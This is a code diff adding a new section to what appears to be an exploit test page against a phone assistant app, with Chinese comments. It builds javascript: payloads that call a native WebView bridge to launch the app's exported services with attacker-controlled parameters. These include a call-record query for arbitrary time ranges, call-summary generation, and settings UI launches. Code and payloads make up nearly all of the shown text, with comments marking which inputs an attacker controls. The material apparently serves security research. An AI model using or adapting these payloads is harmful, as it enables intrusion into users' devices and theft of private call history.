@@ -57,6 +57,18 @@
 <a id="f4" href="#">F4 pkgName 跳应用市场</a>
 <a id="f5" href="#" class="key">F5 parameters 跳内部页</a>
 
+<h3>G 小艺自身高敏感组件（service，可行性高）</h3>
+<p class="note">
+  这些组件 <code>exported=true</code> + 小艺自身持有其权限 → <code>checkAbilityCanLaunch</code> 通过。<br>
+  <code>type=service</code> → <code>appType=service</code> → <code>startServiceExtensionAbility</code> ✅<br>
+  <b>G1/G2 的 <code>want.parameters</code> 完全可控</b>（<code>onRequest</code> 直接读取）。
+</p>
+<a id="g1" href="#" class="key">G1 通话记录查询</a>
+<a id="g2" href="#" class="key">G2 通话摘要生成</a>
+<a id="g3" href="#">G3 摘要服务初始化</a>
+<a id="g4" href="#">G4 通话助理 UI（可能失败）</a>
+<a id="g5" href="#">G5 系统设置 UIExtension（可能失败）</a>
+
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
 <a id="v1" href="#" class="ok">V1 XSS 基线</a>
@@ -287,6 +299,56 @@ T.f5 = 'javascript:document.write(111);'
   + ',' + codes('cct') + ')';
 
 ['f1', 'f2', 'f3', 'f4', 'f5'].forEach(function (k) {
+  var el = document.getElementById(k);
+  if (el) { el.href = dl(h5(T[k])); }
+});
+
+// ===== G 小艺自身高敏感组件（type=service，exported=true，小艺持有权限）=====
+// RegenerateSummaryService.onRequest(want, startId):
+//   this.beginTime = CommonUtil.getValue(want.parameters?.params, 'beginTime')  ← 攻击者可控
+//   await this.queryRecordByBeginTime(this.beginTime)  → CallRecordDb.queryCallRecord(time)  🔴 查通话记录
+//   this.callSummaryGenerate()
+// SummaryResultService.onRequest(want, startId):
+//   businessType = want.parameters?.businessType   ← 攻击者可控
+//   params = want.parameters?.params              ← 攻击者可控
+//   this.generateSummary(params)
+
+// G1 🔴🔴 通话记录查询（beginTime 可控 → 查询任意时间段的通话记录）
+T.g1 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=RegenerateSummaryService&appType=service&parameters='
+          + encodeURIComponent('{"params":{"beginTime":0,"retryNum":1}}'))
+  + ',' + codes('cct') + ')';
+
+// G2 🔴 通话摘要生成（businessType + params 可控）
+T.g2 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=SummaryResultService&appType=service&parameters='
+          + encodeURIComponent('{"businessType":"summaryGenerate","params":{"beginTime":0}}'))
+  + ',' + codes('cct') + ')';
+
+// G3 摘要服务初始化（businessType = SUMMARY_SERVICE_INIT）
+T.g3 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=SummaryResultService&appType=service&parameters='
+          + encodeURIComponent('{"businessType":"summaryServiceInit"}'))
+  + ',' + codes('cct') + ')';
+
+// G4 通话助理 UI（UIExtensionAbility，startAbility 可能失败，仅验证）
+T.g4 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=CallAssistantUIExtentionAbility&parameters='
+          + encodeURIComponent('{"request_page_type":"callAssistant","begin_time":"0"}'))
+  + ',' + codes('cct') + ')';
+
+// G5 系统设置 UIExtension（UIExtensionAbility，startAbility 可能失败，仅验证）
+T.g5 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=SettingExtAbility&parameters='
+          + encodeURIComponent('{"page":"hms_account_home_settings"}'))
+  + ',' + codes('cct') + ')';
+
+['g1', 'g2', 'g3', 'g4', 'g5'].forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
